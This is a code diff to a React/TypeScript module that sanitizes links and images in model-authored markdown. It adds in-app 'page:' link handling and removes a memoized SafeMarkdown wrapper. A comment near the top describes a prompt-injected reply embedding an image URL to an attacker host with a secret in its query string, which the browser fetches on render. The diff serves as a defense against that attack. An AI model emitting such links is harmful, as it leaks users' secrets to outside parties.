@@ -1,5 +1,5 @@
 import React from "react";
-import ReactMarkdown, { defaultUrlTransform, type Components } from "react-markdown";
+import { defaultUrlTransform, type Components } from "react-markdown";
 
 // Model-authored markdown is untrusted: a prompt-injected reply can embed
 // ![x](https://attacker/?d=<secret>) and the browser GETs it on paint — a
@@ -36,6 +36,9 @@ export function isTrustedMediaUrl(url: string): boolean {
  * click → scheme sanitization only, which defaultUrlTransform provides).
  */
 export function safeUrlTransform(url: string, key: string): string {
+  // In-app page links ("page:29", lib/pageLinks.ts): never fetched or
+  // navigated to — the renderer turns them into a button that opens the reader.
+  if (key === "href" && /^\s*(?:page|pg|p)\s*:\s*[0-9a-f:/ -]*\d\s*$/i.test(url)) return url.trim();
   const std = defaultUrlTransform(url);
   if (!std) return "";
   if (key === "src") return isTrustedMediaUrl(std) ? std : "";
@@ -54,28 +57,14 @@ export const safeMarkdownComponents: Components = {
     }
     return <img src={String(src)} alt={alt || ""} title={title || undefined} loading="lazy" className="max-w-full rounded-lg" />;
   },
-  a: ({ href, children, title }) => (
+  // A page link ("page:29") outside the rich renderer has no reader to open:
+  // keep its words, drop the link.
+  a: ({ href, children, title }) => /^\s*(?:page|pg|p)\s*:/i.test(String(href || "")) ? <>{children}</> : (
     <a href={href} title={title || undefined} target="_blank" rel="noopener noreferrer nofollow">
       {children}
     </a>
   ),
 };
 
-/**
- * Model text as markdown, with both safety layers above applied, and parsed
- * only when the text changes.
- *
- * ReactMarkdown parses its text on every render. Chat used it bare inside a
- * component that re-renders on each keystroke in the composer and each chunk
- * of a streaming reply, so every message in the conversation was parsed again
- * each time — the longer the chat, the slower the typing. The props here are
- * a string and two module constants, so React.memo skips every message whose
- * text has not changed; the output is the same.
- */
-export const SafeMarkdown = React.memo(function SafeMarkdown({ children }: { children: string }) {
-  return (
-    <ReactMarkdown urlTransform={safeUrlTransform} components={safeMarkdownComponents}>
-      {children}
-    </ReactMarkdown>
-  );
-});
+// Chat and notes render through src/components/rich/RichMarkdown.tsx
+// (ChatMarkdown / RichMarkdown), which applies both layers above.
